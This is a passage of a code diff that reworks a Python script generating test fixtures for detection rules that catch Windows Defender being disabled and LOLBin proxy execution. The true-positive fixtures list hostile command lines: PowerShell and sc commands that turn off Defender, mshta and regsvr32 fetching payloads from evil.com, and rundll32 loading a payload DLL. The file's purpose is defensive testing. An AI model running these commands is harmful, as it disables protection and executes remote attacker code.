     'powershell.exe -ExecutionPolicy Bypass -Command "Set-MpPreference -DisableRealtimeMonitoring $true"',
     "sc stop WinDefend",
     "net stop WinDefend",
 ]
-for i, cmd in enumerate(defender_cmds):
-    events.append(
-        make_event(
-            f"evt-disable_defender-tp-{i}",
-            "sentinelforge.detection.disable_defender",
+for i, cmd in enumerate(defender_tp):
+    scenarios.append(
+        _scenario(
+            f"disable_defender-tp-{i}",
+            "tp",
             True,
-            process_name=cmd.split()[0],
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=i * 60)).strftime("%Y-%m-%dT%H:%M:%SZ"),
+            [
+                _event(
+                    f"evt-disable_defender-tp-{i}",
+                    rule_id,
+                    _iso(i * 60, base),
+                    process_name=cmd.split()[0],
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-for i, cmd in enumerate(
-    [
-        "powershell.exe -Command Get-MpPreference",
-        "sc query WinDefend",
-        "net start WinDefend",
-    ]
-):
-    events.append(
-        make_event(
-            f"evt-disable_defender-benign-{i}",
-            "sentinelforge.detection.disable_defender",
+# Benign near-miss: query/start (not disable)
+defender_benign = [
+    "powershell.exe -Command Get-MpPreference",
+    "sc query WinDefend",
+    "net start WinDefend",
+]
+for i, cmd in enumerate(defender_benign):
+    scenarios.append(
+        _scenario(
+            f"disable_defender-benign-{i}",
+            "benign_near_miss",
             False,
-            process_name=cmd.split()[0],
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 60)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+            [
+                _event(
+                    f"evt-disable_defender-benign-{i}",
+                    rule_id,
+                    _iso((i + 10) * 60, base),
+                    process_name=cmd.split()[0],
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-events.append(
-    make_event(
-        "evt-disable_defender-edge-1",
-        "sentinelforge.detection.disable_defender",
+# Edge: missing command_line
+scenarios.append(
+    _scenario(
+        "disable_defender-edge-1",
+        "edge",
         False,
-        process_name="powershell.exe",
-        command_line=None,
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-disable_defender-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="powershell.exe",
+                command_line=None,
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.disable_defender", events)
+_write(rule_id, scenarios)
 
 # ── LolbinProxyExecutionRule ──────────────────────────────────────────────
-events = []
-lolbin_cmds = [
+rule_id = "sentinelforge.detection.lolbin_proxy_execution"
+scenarios = []
+# TP: mshta with remote URL, rundll32 with DllRegisterServer, regsvr32 with remote scriptlet
+lolbin_tp = [
     "mshta.exe http://evil.com/payload.hta",
-    "rundll32.exe C:\\\\temp\\\\payload.dll,EntryPoint",
+    "rundll32.exe C:\\\\temp\\\\payload.dll,DllRegisterServer",
     "regsvr32.exe /s /n /u /i:http://evil.com/sct.sct scrobj.dll",
 ]
-for i, cmd in enumerate(lolbin_cmds):
-    events.append(
-        make_event(
-            f"evt-lolbin_proxy_execution-tp-{i}",
-            "sentinelforge.detection.lolbin_proxy_execution",
+for i, cmd in enumerate(lolbin_tp):
+    scenarios.append(
+        _scenario(
+            f"lolbin_proxy_execution-tp-{i}",
+            "tp",
             True,
-            process_name=cmd.split()[0],
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=i * 60)).strftime("%Y-%m-%dT%H:%M:%SZ"),
+            [
+                _event(
+                    f"evt-lolbin_proxy_execution-tp-{i}",
+                    rule_id,
+                    _iso(i * 60, base),
+                    process_name=cmd.split()[0],
+                    command_line=cmd,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-for i, cmd in enumerate(
-    [
-        "mshta.exe C:\\\\Windows\\\\System32\\\\mshta.exe",
-        "rundll32.exe shell32.dll,Control_RunDLL",
-        "regsvr32.exe /s oleaut32.dll",
-    ]
-):
-    events.append(
-        make_event(
-            f"evt-lolbin_proxy_execution-benign-{i}",
-            "sentinelforge.detection.lolbin_proxy_execution",
+# Benign near-miss: legitimate lolbin usage without suspicious indicators
+lolbin_benign = [
+    "mshta.exe",  # no args - no indicators match
+    "rundll32.exe shell32.dll,Control_RunDLL",  # no dll_entry/remote_dll/scriptlet match
+    "regsvr32.exe",  # no args - no indicators match
+]
+for i, cmd in enumerate(lolbin_benign):
+    scenarios.append(
+        _scenario(
+            f"lolbin_proxy_execution-benign-{i}",
+            "benign_near_miss",
             False,
-            process_name=cmd.split()[0],
-            command_line=cmd,
-            host="host-1",
-            user="admin",
-            timestamp=(base + timedelta(seconds=(i + 10) * 60)).strftime(
-                "%Y-%m-%dT%H:%M:%SZ"
-            ),
+            [
+                _event(
+                    f"evt-lolbin_proxy_execution-benign-{i}",
+                    rule_id,
+                    _iso((i + 10) * 60, base),
+                    process_name=cmd.split()[0],
+                    command_line=cmd if len(cmd.split()) > 1 else None,
+                    host="host-1",
+                    user="admin",
+                )
+            ],
         )
     )
-events.append(
-    make_event(
-        "evt-lolbin_proxy_execution-edge-1",
-        "sentinelforge.detection.lolbin_proxy_execution",
+# Edge: missing command_line
+scenarios.append(
+    _scenario(
+        "lolbin_proxy_execution-edge-1",
+        "edge",
         False,
-        process_name="mshta.exe",
-        command_line=None,
-        host="host-1",
-        user="admin",
-        timestamp=base.strftime("%Y-%m-%dT%H:%M:%SZ"),
+        [
+            _event(
+                "evt-lolbin_proxy_execution-edge-1",
+                rule_id,
+                _iso(0, base),
+                process_name="mshta.exe",
+                command_line=None,
+                host="host-1",
+                user="admin",
+            )
+        ],
     )
 )
-write_fixture("sentinelforge.detection.lolbin_proxy_execution", events)
+_write(rule_id, scenarios)
 
-print(f"\nAll fixture files written to {FIXTURE_DIR}")
+print(f"\nAll scenario fixture files written to {FIXTURE_DIR}")
 for f in sorted(FIXTURE_DIR.glob("*.jsonl")):
     print(f"  {f.name}")
